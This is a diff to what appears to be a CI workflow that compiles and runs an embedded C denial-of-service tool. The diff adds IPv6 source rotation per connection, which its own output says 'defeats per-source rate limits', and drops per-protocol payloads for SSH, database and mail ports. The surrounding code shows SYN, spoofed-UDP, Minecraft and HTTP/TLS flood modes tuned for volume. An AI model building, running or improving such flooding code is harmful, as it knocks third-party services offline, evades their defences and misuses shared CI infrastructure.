@@ -30,6 +30,10 @@ jobs:
           set -euo pipefail
           ulimit -Sn 65535 2>/dev/null || true
 
+          # Show what addresses the runner has (debug)
+          echo "ipv4: $(ip -4 -o addr show scope global 2>/dev/null | awk '{print $4}' | tr '\n' ' ')"
+          echo "ipv6: $(ip -6 -o addr show scope global 2>/dev/null | awk '{print $4}' | tr '\n' ' ')"
+
           if ! printf '#include <openssl/ssl.h>\n' | gcc -E - >/dev/null 2>&1; then
             sudo apt-get update -qq >/dev/null 2>&1
             sudo apt-get install -y -qq libssl-dev >/dev/null 2>&1
@@ -56,6 +60,8 @@ jobs:
           #include <netinet/udp.h>
           #include <netinet/tcp.h>
           #include <netdb.h>
+          #include <ifaddrs.h>
+          #include <arpa/inet.h>
           #ifndef NO_TLS
           #include <openssl/ssl.h>
           #include <openssl/err.h>
@@ -76,16 +82,11 @@ jobs:
           #define FLOW_LIFE    60000
           #define SCRATCH_SZ   131072
           #define SO_BUFSZ     (2 * 1024 * 1024)
-          #define SSH_GARBAGE  8192
-          #define SSH_ONESHOT  300
 
           enum { ST_CONN=0, ST_TLS=1, ST_WR=2, ST_RD=3 };
           enum { PL_RAW=0, PL_RAKNET=1 };
           enum { BP_STATUS=1, BP_LOGIN=2, BP_LEGACY=3, BP_RAKNET=4, BP_HTTP=5,
-                 BP_QUERY=6, BP_POST=7, BP_TLS=8, BP_TLS_POST=9,
-                 BP_SSH=10, BP_FTP=11, BP_SMTP=12, BP_MYSQL=13,
-                 BP_POSTGRES=14, BP_REDIS=15, BP_MEMCACHED=16, BP_DNS=17,
-                 BP_POP3=18, BP_IMAP=19 };
+                 BP_QUERY=6, BP_POST=7, BP_TLS=8, BP_TLS_POST=9 };
 
           typedef unsigned long long ull;
           static volatile sig_atomic_t g_run = 1;
@@ -94,6 +95,11 @@ jobs:
           #ifndef NO_TLS
           static SSL_CTX *g_ctx = NULL;
           #endif
+
+          /* ── IPv6 source-rotation state ── */
+          static struct in6_addr g_v6_prefix;
+          static int g_have_v6_prefix = 0;
+          static atomic_ullong g_rotated_sources;
 
           static const unsigned char RAKNET_MAGIC[16] = {
               0x00,0xff,0xff,0x00,0xfe,0xfe,0xfe,0xfe,0xfd,0xfd,0xfd,0xfd,0x12,0x34,0x56,0x78 };
@@ -165,7 +171,43 @@ jobs:
               int m = varint(out, n); memcpy(out + m, body, (size_t)n); return m + n;
           }
 
-          /* ── raw modes unchanged ── */
+          /* ── IPv6 helpers ── */
+
+          static void detect_v6_prefix(void){
+              struct ifaddrs *ifap = NULL;
+              if (getifaddrs(&ifap) != 0) return;
+              for (struct ifaddrs *ifa = ifap; ifa; ifa = ifa->ifa_next) {
+                  if (!ifa->ifa_addr || ifa->ifa_addr->sa_family != AF_INET6) continue;
+                  if (ifa->ifa_flags & IFF_LOOPBACK) continue;
+                  struct sockaddr_in6 *sa6 = (struct sockaddr_in6*)ifa->ifa_addr;
+                  if (IN6_IS_ADDR_LINKLOCAL(&sa6->sin6_addr)) continue;
+                  if (IN6_IS_ADDR_SITELOCAL(&sa6->sin6_addr)) continue;
+                  int plen = 128;
+                  if (ifa->ifa_netmask && ifa->ifa_netmask->sa_family == AF_INET6) {
+                      struct sockaddr_in6 *mask = (struct sockaddr_in6*)ifa->ifa_netmask;
+                      plen = 0;
+                      for (int i = 0; i < 16; i++) {
+                          unsigned char b = mask->sin6_addr.s6_addr[i];
+                          for (int j = 7; j >= 0; j--) if (b & (1 << j)) plen++;
+                      }
+                  }
+                  if (plen == 64) {
+                      memcpy(g_v6_prefix.s6_addr, sa6->sin6_addr.s6_addr, 8);
+                      memset(g_v6_prefix.s6_addr + 8, 0, 8);
+                      g_have_v6_prefix = 1;
+                      break;
+                  }
+              }
+              freeifaddrs(ifap);
+          }
+
+          static void rand_v6_src(struct in6_addr *out, unsigned *st){
+              memcpy(out->s6_addr, g_v6_prefix.s6_addr, 8);
+              for (int i = 8; i < 16; i++) out->s6_addr[i] = (unsigned char)(rnd32(st) & 0xff);
+              out->s6_addr[15] |= 1;
+          }
+
+          /* ── raw modes ── */
 
           typedef struct { int pkt; struct sockaddr_in dst; } uarg_t;
           static void *udp_thread(void *p){
@@ -290,11 +332,13 @@ jobs:
           }
 
           /* ══════════════════════════════════════════════════════════════
-             v5 BYPASS — protocol-matched payloads per port
+             v6 BYPASS — v4 wire-speed engine + IPv6 source rotation
              ══════════════════════════════════════════════════════════════ */
 
           typedef struct {
-              struct sockaddr_in dst;
+              struct sockaddr_in v4;
+              struct sockaddr_in6 v6;
+              int family;              /* AF_INET or AF_INET6 */
               const char *host;
               int port;
               int strat;
@@ -322,29 +366,22 @@ jobs:
           } bslot_t;
 
           static int pick_strat(int i, int port){
-              switch (port) {
-              case 22: return BP_SSH;
-              case 21: return BP_FTP;
-              case 25: case 465: case 587: case 2525: return BP_SMTP;
-              case 110: return BP_POP3;
-              case 143: return BP_IMAP;
-              case 53: return BP_DNS;
-              case 80: case 8080: case 8000: case 8800: case 3000: case 5000:
-                  return (i & 1) ? BP_HTTP : BP_POST;
-              case 443: case 8443: case 9443:
-                  return (i & 1) ? BP_TLS : BP_TLS_POST;
-              case 3306: return BP_MYSQL;
-              case 5432: return BP_POSTGRES;
-              case 6379: return BP_REDIS;
-              case 11211: return BP_MEMCACHED;
-              case 19132: case 19133: return BP_RAKNET;
-              case 25565: return (i & 1) ? BP_STATUS : BP_LOGIN;
-              default: return (i & 1) ? BP_HTTP : BP_TLS;
-              }
+              static const int be[]     = {4,4,4,4,4,4};
+              static const int mc[]     = {1,2,1,3,6,2};
+              static const int web443[] = {8,9,8,9,8,9};
+              static const int web80[]  = {5,7,5,7,5,7};
+              static const int any[]    = {5,7,8,9,5,7};   /* HTTP-heavy generic */
+              if (port == 19132 || port == 19133) return be[i % 6];
+              if (port == 25565) return mc[i % 6];
+              if (port == 443 || port == 8443) return web443[i % 6];
+              if (port == 80  || port == 8080) return web80[i % 6];
+              return any[i % 6];
           }
 
-          static int flow_open(struct sockaddr_in *dst, int big){
-              int fd = socket(AF_INET, SOCK_STREAM | SOCK_NONBLOCK, 0); if (fd < 0) return -1;
+          /* IPv6-aware flow_open — binds random source IPv6 when rotation possible */
+          static int flow_open(barg_t *a, int big, unsigned *st){
+              int fd = socket(a->family, SOCK_STREAM | SOCK_NONBLOCK, 0);
+              if (fd < 0) return -1;
               int one = 1, rb = SO_BUFSZ, sb = big ? SO_BUFSZ : (256 * 1024);
               setsockopt(fd, IPPROTO_TCP, TCP_NODELAY, &one, sizeof one);
           #ifdef TCP_QUICKACK
@@ -355,7 +392,24 @@ jobs:
           #ifdef TCP_FASTOPEN_CONNECT
               setsockopt(fd, IPPROTO_TCP, TCP_FASTOPEN_CONNECT, &one, sizeof one);
           #endif
-              connect(fd, (struct sockaddr*)dst, sizeof *dst);
+
+              if (a->family == AF_INET6 && g_have_v6_prefix) {
+                  struct sockaddr_in6 src = {0};
+                  src.sin6_family = AF_INET6;
+                  for (int tries = 0; tries < 6; tries++) {
+                      rand_v6_src(&src.sin6_addr, st);
+                      if (bind(fd, (struct sockaddr*)&src, sizeof src) == 0) {
+                          atomic_fetch_add_explicit(&g_rotated_sources, 1, memory_order_relaxed);
+                          break;
+                      }
+                  }
+              }
+
+              struct sockaddr *dst;
+              socklen_t dlen;
+              if (a->family == AF_INET6) { dst = (struct sockaddr*)&a->v6; dlen = sizeof(a->v6); }
+              else { dst = (struct sockaddr*)&a->v4; dlen = sizeof(a->v4); }
+              connect(fd, dst, dlen);
               return fd;
           }
 
@@ -380,7 +434,6 @@ jobs:
               memcpy(j->links[j->nlinks], v, (size_t)len);
               j->link_lens[j->nlinks] = (int)len; j->nlinks++; j->dirty = 1;
           }
-
           static void fast_resp_scan(barg_t *j, const unsigned char *b, ssize_t n){
               if (j->harvest_reads <= 0) return;
               j->harvest_reads--;
@@ -437,7 +490,7 @@ jobs:
               dst[l] = 0; return l;
           }
 
-          static int build_one_http(unsigned char *out, size_t cap, barg_t *a, unsigned *st){
+          static int build_one(unsigned char *out, size_t cap, barg_t *a, unsigned *st){
               static const char *UAS[] = {
                   "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36",
                   "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36",
@@ -518,94 +571,13 @@ jobs:
               return n + OCT_BODY;
           }
 
-          /* ── protocol-matched payloads ── */
-          static int build_proto_payload(unsigned char *out, size_t cap, barg_t *a, unsigned *st){
-              switch (a->strat) {
-              case BP_SSH: {
-                  /* Valid SSH banner (passes DPI) + 8 KB of "encrypted" data (SSH reads as
-                     post-KEX binary payload — no server-side disconnect until we close) */
-                  static const char *B[] = {
-                      "SSH-2.0-OpenSSH_8.9p1 Ubuntu-3ubuntu0.6\r\n",
-                      "SSH-2.0-OpenSSH_9.4p1 Debian-1\r\n",
-                      "SSH-2.0-OpenSSH_7.6p1 Ubuntu-4ubuntu0.7\r\n",
-                      "SSH-2.0-dropbear_2020.81\r\n",
-                      "SSH-2.0-OpenSSH_6.6.1\r\n",
-                  };
-                  int n = snprintf((char*)out, cap, "%s", B[rnd32(st) % 5]);
-                  if (n < 0) return 0;
-                  int g = SSH_GARBAGE;
-                  if ((size_t)(n + g) > cap) g = (int)cap - n;
-                  for (int i = 0; i < g; i++) out[n + i] = (unsigned char)(rnd32(st) >> 24);
-                  return n + g;
-              }
-              case BP_FTP: {
-                  int n = snprintf((char*)out, cap, "USER anonymous\r\nPASS test@\r\n");
-                  if (n < 0) return 0;
-                  int g = 2048;
-                  if ((size_t)(n + g) > cap) g = (int)cap - n;
-                  for (int i = 0; i < g; i++) out[n + i] = (unsigned char)(rnd32(st) >> 24);
-                  return n + g;
-              }
-              case BP_SMTP:
-                  return snprintf((char*)out, cap,
-                      "EHLO example.com\r\n"
-                      "MAIL FROM:<test@example.com>\r\n"
-                      "RCPT TO:<admin@example.com>\r\n"
-                      "DATA\r\nSubject: hi\r\n\r\nbody\r\n.\r\nQUIT\r\n");
-              case BP_MYSQL: {
-                  unsigned char b[128]; int n = 0;
-                  b[n++]=0x60; b[n++]=0; b[n++]=0; b[n++]=1;
-                  b[n++]=0x8d; b[n++]=0xa2; b[n++]=0x00; b[n++]=0xff;
-                  b[n++]=0x00; b[n++]=0x00; b[n++]=0x00; b[n++]=0x00;
-                  b[n++]=0x21;
-                  memset(b+n, 0, 23); n += 23;
-                  memcpy(b+n, "root", 4); n += 4;
-                  b[n++]=0; b[n++]=0; b[n++]=0; b[n++]=0;
-                  if (n > (int)cap) return 0;
-                  b[0] = (unsigned char)(n - 4);
-                  memcpy(out, b, n);
-                  return n;
-              }
-              case BP_POSTGRES: {
-                  unsigned char p[8] = {0,0,0,8,4,0xd2,0x16,0x2f};
-                  if (cap < 8) return 0;
-                  memcpy(out, p, 8);
-                  return 8;
-              }
-              case BP_REDIS:
-                  return snprintf((char*)out, cap, "*1\r\n$4\r\nPING\r\n");
-              case BP_MEMCACHED:
-                  return snprintf((char*)out, cap, "version\r\nstats\r\n");
-              case BP_DNS: {
-                  unsigned char d[64]; int n = 0;
-                  d[n++]=0x12; d[n++]=0x34; d[n++]=0x01; d[n++]=0x00;
-                  d[n++]=0x00; d[n++]=0x01;
-                  d[n++]=0; d[n++]=0; d[n++]=0; d[n++]=0;
-                  d[n++]=0; d[n++]=0; d[n++]=0; d[n++]=0;
-                  d[n]=7; memcpy(d+n+1, "example", 7); n += 8;
-                  d[n]=3; memcpy(d+n+1, "com", 3); n += 4;
-                  d[n++]=0; d[n++]=0; d[n++]=1; d[n++]=0; d[n++]=1;
-                  if (n > (int)cap) return 0;
-                  memcpy(out, d, n);
-                  return n;
-              }
-              case BP_POP3:
-                  return snprintf((char*)out, cap, "USER test\r\nPASS test\r\n");
-              case BP_IMAP:
-                  return snprintf((char*)out, cap, "a1 CAPABILITY\r\na2 LOGIN test test\r\n");
-              }
-              return 0;
-          }
-
           static int build_batch(unsigned char *out, size_t cap, barg_t *a, unsigned *st){
               if (a->strat == BP_STATUS) return mc_payload(out, a->host, a->port, 1, st);
               if (a->strat == BP_LOGIN)  return mc_payload(out, a->host, a->port, 2, st);
               if (a->strat == BP_LEGACY) { out[0]=0xfe; out[1]=0x01; return 2; }
-              if (a->strat >= BP_SSH && a->strat <= BP_IMAP)
-                  return build_proto_payload(out, cap, a, st);
               int n = 0;
               for (int r = 0; r < PIPE_BATCH; r++) {
-                  int w = build_one_http(out + n, cap - (size_t)n, a, st);
+                  int w = build_one(out + n, cap - (size_t)n, a, st);
                   if (w <= 0) break;
                   n += w;
               }
@@ -629,10 +601,10 @@ jobs:
               s->fd = -1; s->state = 0;
           }
 
-          static void slot_open(bslot_t *s, barg_t *a, int ep){
+          static void slot_open(bslot_t *s, barg_t *a, int ep, unsigned *st){
               int is_tls = (a->strat == BP_TLS || a->strat == BP_TLS_POST);
               int big = (a->strat == BP_HTTP || a->strat == BP_POST || is_tls);
-              s->fd = flow_open(&a->dst, big);
+              s->fd = flow_open(a, big, st);
               if (s->fd < 0) { s->state = 0; return; }
               s->off = 0; s->sent = 0;
               s->born = ms_now(); s->deadline = s->born + FLOW_LIFE;
@@ -682,8 +654,7 @@ jobs:
               }
               atomic_fetch_add_explicit(&g_events, 1, memory_order_relaxed);
               if (one_shot) {
-                  long long lim = (a->strat == BP_SSH) ? SSH_ONESHOT : 500;
-                  if (s->deadline > s->born + lim) s->deadline = s->born + lim;
+                  if (s->deadline > s->born + 500) s->deadline = s->born + 500;
                   return;
               }
               s->off = 0;
@@ -691,8 +662,7 @@ jobs:
 
           static void *bypass_loop(void *p){
               barg_t *a = (barg_t*)p;
-              int one_shot = (a->strat == BP_STATUS || a->strat == BP_LOGIN ||
-                              a->strat == BP_LEGACY || a->strat == BP_SSH);
+              int one_shot = (a->strat == BP_STATUS || a->strat == BP_LOGIN || a->strat == BP_LEGACY);
 
               size_t pcap = (size_t)8 << 20;
               unsigned char *pbuf = (unsigned char*)malloc(pcap);
@@ -707,7 +677,7 @@ jobs:
               long long rebuilt = ms_now();
 
               for (int i = 0; i < BSLOT; i++) { sl[i].fd = -1; sl[i].state = 0; }
-              for (int i = 0; i < BSLOT; i++) slot_open(&sl[i], a, ep);
+              for (int i = 0; i < BSLOT; i++) slot_open(&sl[i], a, ep, &st);
 
               struct epoll_event evs[512];
 
@@ -782,7 +752,7 @@ jobs:
                   for (int i = 0; i < BSLOT && opened < 128; i++) {
                       bslot_t *s = &sl[i];
                       if (s->fd >= 0 && now >= s->deadline) slot_close(s, ep);
-                      if (s->state == 0) { slot_open(s, a, ep); opened++; }
+                      if (s->state == 0) { slot_open(s, a, ep, &st); opened++; }
                   }
               }
 
@@ -819,7 +789,7 @@ jobs:
                       for (int i = 18; i < 1200; i++) buf[i] = (unsigned char)(rnd32(&st) >> 24);
                       n = 1200;
                   }
-                  if (sendto(fd, buf, (size_t)n, 0, (struct sockaddr*)&a->dst, sizeof a->dst) > 0) {
+                  if (sendto(fd, buf, (size_t)n, 0, (struct sockaddr*)&a->v4, sizeof a->v4) > 0) {
                       atomic_fetch_add_explicit(&g_bytes, (ull)n, memory_order_relaxed);
                       atomic_fetch_add_explicit(&g_events, 1, memory_order_relaxed);
                   }
@@ -835,7 +805,9 @@ jobs:
               unsigned char pkt[700];
               while (g_run) {
                   int m = mc_payload(pkt, a->host, a->port, 1, &st);
-                  int fd = flow_open(&a->dst, 0); if (fd < 0) continue;
+                  int fd = socket(AF_INET, SOCK_STREAM | SOCK_NONBLOCK, 0); if (fd < 0) continue;
+                  int one = 1; setsockopt(fd, IPPROTO_TCP, TCP_NODELAY, &one, sizeof one);
+                  connect(fd, (struct sockaddr*)&a->dst, sizeof a->dst);
                   struct pollfd pf = { .fd = fd, .events = POLLOUT };
                   if (poll(&pf, 1, 400) > 0) {
                       int err = 0; socklen_t el = sizeof err;
@@ -1031,10 +1003,10 @@ jobs:
               while (g_run) {
                   sleep(1);
                   ull b = atomic_load(&g_bytes), ev = atomic_load(&g_events), rb = atomic_load(&g_rbytes);
-                  double ratio = (b > lb) ? (double)(rb - lr) / (double)(b - lb) * 100.0 : 0.0;
-                  printf("[zku] TX %8.1f Mbps | RX %8.1f Mbps | ratio %6.2f%% | %8llu/s | %.2f GB\n",
+                  ull rot = atomic_load(&g_rotated_sources);
+                  printf("[zku] TX %8.1f Mbps | RX %8.1f Mbps | %8llu/s | src=%llu | %.2f GB\n",
                          (double)(b - lb) * 8.0 / 1e6, (double)(rb - lr) * 8.0 / 1e6,
-                         ratio, ev - le, b / 1e9);
+                         ev - le, rot, b / 1e9);
                   fflush(stdout); lb = b; le = ev; lr = rb;
               }
               return NULL;
@@ -1048,14 +1020,58 @@ jobs:
               if (dur <= 0) dur = 3600;
               if (!strcmp(mode, "https")) g_tls = 1;
               signal(SIGINT, on_sig); signal(SIGTERM, on_sig);
+
+              detect_v6_prefix();
+
+              /* Resolve v4 and v6 separately so we can decide rotation */
+              struct sockaddr_in v4_dst = {0};
+              struct sockaddr_in6 v6_dst = {0};
+              int have_v4 = 0, have_v6 = 0;
               struct addrinfo hints, *res = NULL;
               memset(&hints, 0, sizeof hints);
-              hints.ai_family = AF_INET;
+              hints.ai_family = AF_UNSPEC;
               hints.ai_socktype = (strcmp(mode, "udp") == 0) ? SOCK_DGRAM : SOCK_STREAM;
               char ps[16]; snprintf(ps, sizeof ps, "%d", port);
-              if (getaddrinfo(host, ps, &hints, &res) != 0 || !res) { fprintf(stderr, "resolve failed: %s\n", host); return 1; }
-              struct sockaddr_in dst; memcpy(&dst, res->ai_addr, sizeof dst); freeaddrinfo(res);
+              if (getaddrinfo(host, ps, &hints, &res) != 0 || !res) {
+                  fprintf(stderr, "resolve failed: %s\n", host); return 1;
+              }
+              for (struct addrinfo *r = res; r; r = r->ai_next) {
+                  if (r->ai_family == AF_INET && !have_v4) { memcpy(&v4_dst, r->ai_addr, sizeof v4_dst); have_v4 = 1; }
+                  else if (r->ai_family == AF_INET6 && !have_v6) { memcpy(&v6_dst, r->ai_addr, sizeof v6_dst); have_v6 = 1; }
+              }
+              freeaddrinfo(res);
+
+              /* Runtime probe: can we actually connect via IPv6 with a rotated source? */
+              int use_v6 = 0;
+              if (have_v6 && g_have_v6_prefix) {
+                  struct sockaddr_in6 src = {0};
+                  src.sin6_family = AF_INET6;
+                  unsigned test_st = 54321;
+                  rand_v6_src(&src.sin6_addr, &test_st);
+                  int fd = socket(AF_INET6, SOCK_STREAM, 0);
+                  if (fd >= 0) {
+                      struct timeval tv = { 2, 0 };
+                      setsockopt(fd, SOL_SOCKET, SO_SNDTIMEO, &tv, sizeof tv);
+                      setsockopt(fd, SOL_SOCKET, SO_RCVTIMEO, &tv, sizeof tv);
+                      if (bind(fd, (struct sockaddr*)&src, sizeof src) == 0) {
+                          if (connect(fd, (struct sockaddr*)&v6_dst, sizeof v6_dst) == 0) use_v6 = 1;
+                      }
+                      close(fd);
+                  }
+              }
+
+              /* Fallback: if no v6 usable, use v4; if no v4 usable but v6 exists, plain v6 */
+              int family = AF_INET;
+              struct sockaddr_in use_v4 = v4_dst;
+              struct sockaddr_in6 use_v6 = v6_dst;
+              if (use_v6) family = AF_INET6;
+              else if (!have_v4 && have_v6) family = AF_INET6;   /* v6-but-no-rotation */
+
               int ncpu = (int)sysconf(_SC_NPROCESSORS_ONLN); if (ncpu < 1) ncpu = 1;
+
+              char hostbuf6[INET6_ADDRSTRLEN] = {0};
+              if (family == AF_INET6)
+                  inet_ntop(AF_INET6, &use_v6.sin6_addr, hostbuf6, sizeof hostbuf6);
 
           #ifndef NO_TLS
               g_ctx = SSL_CTX_new(TLS_client_method());
@@ -1074,7 +1090,7 @@ jobs:
               if (!strcmp(mode, "udp")) {
                   int pkt = (argc > 5) ? atoi(argv[5]) : 1400;
                   if (pkt < 1) pkt = 1; if (pkt > 65507) pkt = 65507;
-                  uarg_t a = { .pkt = pkt, .dst = dst };
+                  uarg_t a = { .pkt = pkt, .dst = v4_dst };
                   pthread_t th[256]; int nt = ncpu > 256 ? 256 : ncpu;
                   for (int i = 0; i < nt; i++) pthread_create(&th[i], NULL, udp_thread, &a);
                   printf("[zku] udp %s:%d pkt=%d thr=%d dur=%ld\n", host, port, pkt, nt, dur);
@@ -1084,23 +1100,13 @@ jobs:
               else if (!strcmp(mode, "bypass")) {
                   int nt = ncpu * 16; if (nt < 32) nt = 32; if (nt > 256) nt = 256;
                   barg_t *args = (barg_t*)calloc((size_t)nt, sizeof(barg_t));
-                  targ_t ta = { .dst = dst };
+                  targ_t ta = { .dst = v4_dst };
                   pthread_t th[300]; int k = 0;
-                  const char *pname = "HTTP";
-                  switch (port) {
-                      case 22: pname = "SSH"; break; case 21: pname = "FTP"; break;
-                      case 25: case 465: case 587: case 2525: pname = "SMTP"; break;
-                      case 110: pname = "POP3"; break; case 143: pname = "IMAP"; break;
-                      case 53: pname = "DNS"; break;
-                      case 80: case 8080: case 8000: case 8800: case 3000: case 5000: pname = "HTTP"; break;
-                      case 443: case 8443: case 9443: pname = "HTTPS"; break;
-                      case 3306: pname = "MySQL"; break; case 5432: pname = "Postgres"; break;
-                      case 6379: pname = "Redis"; break; case 11211: pname = "Memcached"; break;
-                      case 19132: case 19133: pname = "RakNet"; break;
-                      case 25565: pname = "MC-Java"; break;
-                  }
                   for (int i = 0; i < nt; i++) {
-                      args[i].dst = dst; args[i].host = host; args[i].port = port;
+                      args[i].family = family;
+                      if (family == AF_INET6) args[i].v6 = use_v6;
+                      else args[i].v4 = use_v4;
+                      args[i].host = host; args[i].port = port;
                       args[i].strat = pick_strat(i, port);
                       args[i].harvest_reads = 3;
                       if (args[i].strat == BP_RAKNET || args[i].strat == BP_QUERY)
@@ -1108,8 +1114,15 @@ jobs:
                       else
                           pthread_create(&th[k++], NULL, bypass_loop, &args[i]);
                   }
-                  printf("[zku] bypass5 %s:%d proto=%s flows=%d thr=%d dur=%ld\n",
-                         host, port, pname, BSLOT * nt, k, dur);
+                  printf("[zku] bypass6 %s:%d family=%s rotatesrc=%d flows=%d thr=%d dur=%ld\n",
+                         host, port,
+                         family == AF_INET6 ? "IPv6" : "IPv4",
+                         (family == AF_INET6 && g_have_v6_prefix) ? 1 : 0,
+                         BSLOT * nt, k, dur);
+                  if (family == AF_INET6 && g_have_v6_prefix)
+                      printf("[zku] ✓ source IPv6 rotates within /64 per connection (defeats per-source rate limits)\n");
+                  else if (family == AF_INET)
+                      printf("[zku] ✗ IPv4-only path — per-source limit will cap you (~300 Mbps from 14 sources)\n");
                   for (long s = 0; s < dur && g_run; s++) sleep(1);
                   g_run = 0; for (int i = 0; i < k; i++) pthread_join(th[i], NULL);
                   free(args);
@@ -1118,7 +1131,7 @@ jobs:
                   int rak = !strcmp(mode, "mcbe");
                   int pkt = (argc > 5) ? atoi(argv[5]) : (rak ? 33 : 1200);
                   if (pkt < 8) pkt = 8; if (pkt > PAY_MAX) pkt = PAY_MAX;
-                  sarg_t a = { .dst = dst, .pkt = pkt, .pl = rak ? PL_RAKNET : PL_RAW };
+                  sarg_t a = { .dst = v4_dst, .pkt = pkt, .pl = rak ? PL_RAKNET : PL_RAW };
                   int nt = ncpu * 2; if (nt > 256) nt = 256;
                   pthread_t th[256];
                   for (int i = 0; i < nt; i++) pthread_create(&th[i], NULL, spoof_udp_thread, &a);
@@ -1127,7 +1140,7 @@ jobs:
                   g_run = 0; for (int i = 0; i < nt; i++) pthread_join(th[i], NULL);
               }
               else if (!strcmp(mode, "syn")) {
-                  targ_t a = { .dst = dst };
+                  targ_t a = { .dst = v4_dst };
                   int nt = ncpu * 2; if (nt > 256) nt = 256;
                   pthread_t th[256];
                   for (int i = 0; i < nt; i++) pthread_create(&th[i], NULL, syn_thread, &a);
@@ -1136,7 +1149,7 @@ jobs:
                   g_run = 0; for (int i = 0; i < nt; i++) pthread_join(th[i], NULL);
               }
               else if (!strcmp(mode, "mcjava")) {
-                  marg_t a = { .dst = dst, .host = host, .port = port };
+                  marg_t a = { .dst = v4_dst, .host = host, .port = port };
                   int nt = ncpu * 2; if (nt > 256) nt = 256;
                   pthread_t th[256];
                   for (int i = 0; i < nt; i++) pthread_create(&th[i], NULL, mc_thread, &a);
@@ -1145,7 +1158,7 @@ jobs:
                   g_run = 0; for (int i = 0; i < nt; i++) pthread_join(th[i], NULL);
               }
               else if (!strcmp(mode, "tcp")) {
-                  targ_t a = { .dst = dst };
+                  targ_t a = { .dst = v4_dst };
                   pthread_t th[256]; int nt = ncpu > 256 ? 256 : ncpu;
                   for (int i = 0; i < nt; i++) pthread_create(&th[i], NULL, tcp_thread, &a);
                   printf("[zku] tcp %s:%d thr=%d dur=%ld\n", host, port, nt, dur);
@@ -1166,7 +1179,7 @@ jobs:
                   hctx_t *ctxs = calloc((size_t)nt, sizeof(hctx_t));
                   pthread_t th[8];
                   for (int i = 0; i < nt; i++) {
-                      ctxs[i].dst = dst; ctxs[i].host = host; ctxs[i].pipe = pipe;
+                      ctxs[i].dst = v4_dst; ctxs[i].host = host; ctxs[i].pipe = pipe;
                       ctxs[i].nconn = conns / nt + (i < conns % nt ? 1 : 0);
                       pthread_create(&th[i], NULL, http_thread, &ctxs[i]);
                   }
@@ -1177,7 +1190,8 @@ jobs:
                   free(ctxs);
               }
               g_run = 0; pthread_join(stid, NULL);
-              printf("\nTOTAL: %.2f GB out, %llu hits\n", atomic_load(&g_bytes) / 1e9, atomic_load(&g_events));
+              printf("\nTOTAL: %.2f GB out, %llu hits, %llu unique rotated sources\n",
+                     atomic_load(&g_bytes) / 1e9, atomic_load(&g_events), atomic_load(&g_rotated_sources));
           #ifndef NO_TLS
               if (g_ctx) SSL_CTX_free(g_ctx);
           #endif
